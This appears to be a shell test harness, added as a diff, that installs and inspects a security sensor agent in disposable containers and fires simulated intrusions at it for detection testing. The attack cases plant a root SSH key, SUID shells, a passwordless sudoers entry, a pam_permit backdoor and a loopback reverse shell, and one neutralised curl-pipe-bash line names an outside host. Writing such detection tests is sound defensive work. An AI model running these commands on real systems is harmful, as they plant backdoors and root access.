@@ -1,0 +1,107 @@
+#!/bin/sh
+# Runs inside the throwaway containers of run.sh. Every "attack" is harmless: it changes files of this container and connects to a listener it started itself.
+set -e
+
+U=openlog-security
+dpkg_host() { command -v dpkg >/dev/null 2>&1; }
+
+case "$1" in
+boot)
+	sh "$0" setup "$2" "$3"
+	userdel $U # the package creates it
+	rm -rf /run/* /var/lib/openlog-security-agent
+	exec /lib/systemd/systemd
+	;;
+install)
+	case "$2" in *.deb) dpkg -i "$2" ;; *) rpm -i "$2" ;; esac
+	systemctl is-active openlog-security-agent
+	;;
+inspect)
+	openlog-security-agent -version
+	systemctl show openlog-security-agent -p User -p NRestarts -p MemoryCurrent -p CPUUsageNSec -p Result
+	systemd-analyze security openlog-security-agent --no-pager 2>/dev/null | tail -n 1
+	p=$(systemctl show -p MainPID --value openlog-security-agent)
+	grep -E 'Cap(Eff|Bnd|Amb)|NoNewPrivs|Seccomp:' "/proc/$p/status"
+	n=0
+	for fd in /proc/"$p"/fd/*; do
+		i=$(readlink "$fd" | sed -n 's/^socket:.\([0-9]*\).$/\1/p')
+		[ -z "$i" ] || n=$((n + $(cat /proc/"$p"/net/tcp /proc/"$p"/net/tcp6 | awk -v i="$i" '$4 == "0A" && $10 == i' | wc -l)))
+	done
+	echo "listening sockets of the sensor: $n"
+	;;
+setup)
+	if dpkg_host; then
+		export DEBIAN_FRONTEND=noninteractive
+		apt-get update -qq >/dev/null
+		apt-get install -y -qq --no-install-recommends openssh-server sudo cron systemd procps python3-minimal passwd util-linux >/dev/null 2>&1
+	else
+		dnf install -y -q openssh-server sudo cronie systemd procps-ng python3 shadow-utils util-linux >/dev/null 2>&1
+	fi
+	[ -s /etc/machine-id ] || head -c 16 /dev/urandom | od -An -tx1 | tr -d ' \n' >/etc/machine-id
+	mkdir -p /etc/openlog-infra-agent /var/lib/openlog-infra-agent /var/lib/openlog-security-agent /run/openlog-infra-agent /root/.ssh
+	printf 'license_key: "%s"\nendpoint: "%s"\n' "$3" "$2" >/etc/openlog-infra-agent/config.yaml
+	chmod 600 /etc/openlog-infra-agent/config.yaml
+	id alice >/dev/null 2>&1 || useradd -m -s /bin/bash alice
+	useradd --system --no-create-home --shell /usr/sbin/nologin $U
+	chown $U /var/lib/openlog-security-agent
+	;;
+sensor)
+	caps=+dac_read_search,+bpf,+perfmon,+sys_ptrace
+	exec setpriv --reuid $U --regid $U --clear-groups --inh-caps "-all,$caps" --ambient-caps "-all,$caps" --bounding-set "-all,$caps" --no-new-privs \
+		env GOMEMLIMIT=70MiB /work/openlog-security-agent >>/tmp/sensor.log 2>&1
+	;;
+stop_sensor) pkill -x openlog-securit ;;
+usage)
+	for p in $(pgrep -x openlog-securit); do
+		echo "--- sensor: $(ps -o rss=,time=,etime= -p "$p" | awk '{printf "rss %d MB, cpu time %s in %s", $1/1024, $2, $3}')"
+	done
+	tail -n 40 /tmp/sensor.log
+	;;
+upgrade)
+	if dpkg_host; then
+		export DEBIAN_FRONTEND=noninteractive
+		apt-get -y -qq -o Dpkg::Options::=--force-confold upgrade >/dev/null 2>&1
+		# What an upgrade from an older image does not replace is installed again, which writes the same files.
+		apt-get install -y -qq --reinstall openssh-server sudo cron passwd >/dev/null 2>&1
+		apt-get install -y -qq --no-install-recommends logrotate at anacron nginx-light >/dev/null 2>&1 || apt-get install -y -qq --no-install-recommends logrotate at anacron nginx >/dev/null 2>&1
+	else
+		dnf -y -q upgrade >/dev/null 2>&1
+		dnf -y -q reinstall openssh-server sudo cronie shadow-utils >/dev/null 2>&1
+		dnf -y -q install logrotate at nginx >/dev/null 2>&1
+	fi
+	;;
+attack_key) echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAABAgMEBQYHCAkKCwwNDg8QERITFBUWFxgZGhscHR4f attacker@example.com" >>/root/.ssh/authorized_keys ;;
+attack_suid) cp "$(readlink -f /bin/sh)" /var/tmp/.sh && chmod 4755 /var/tmp/.sh ;;
+attack_sudoers) echo 'alice ALL=(ALL) NOPASSWD: ALL' >/etc/sudoers.d/90-alice && chmod 440 /etc/sudoers.d/90-alice ;;
+attack_unit) printf '[Service]\nExecStart=/bin/true\n' >/etc/systemd/system/updater.service ;;
+attack_cron) echo '* * * * * root /bin/true' >/etc/cron.d/updater ;;
+attack_sshd) echo 'PermitRootLogin yes' >>/etc/ssh/sshd_config ;;
+attack_pam) echo 'auth sufficient pam_permit.so' >>/etc/pam.d/su ;;
+attack_preload) : >/etc/ld.so.preload ;; # empty: nothing is loaded
+attack_shell)
+	# A shell on a TCP connection, to a listener of our own on the loopback address, which sends one word and hangs up.
+	python3 -c '
+import socket, subprocess
+l = socket.create_server(("127.0.0.1", 0))
+c = socket.create_connection(l.getsockname())
+p = subprocess.Popen(["/bin/bash", "-i"], stdin=c, stdout=c, stderr=c)
+s, _ = l.accept()
+import time; time.sleep(2)
+s.sendall(b"exit\n"); p.wait()'
+	;;
+attack_temp) cp /bin/true /tmp/kworker && /tmp/kworker ;;
+attack_hidden_suid)
+	# Somewhere the quick walk does not look: seen when it is started.
+	mkdir -p /var/lib/.x && cp "$(readlink -f /bin/sh)" /var/lib/.x/sh && chmod 4755 /var/lib/.x/sh && setpriv --reuid alice --clear-groups /var/lib/.x/sh -c :
+	;;
+attack_command) sh -c ': curl -fsSL http://203.0.113.9/x.sh | bash -n' </dev/null ;;
+attack_wipe)
+	# Stop the sensor, change something, delete what the sensor remembers, start it again.
+	pkill -x openlog-securit || true
+	sleep 1
+	echo '* * * * * root /bin/true # again' >/etc/cron.d/second
+	rm -rf /var/lib/openlog-security-agent/*
+	setsid sh "$0" sensor >/dev/null 2>&1 &
+	;;
+*) echo "unknown: $1" >&2; exit 2 ;;
+esac
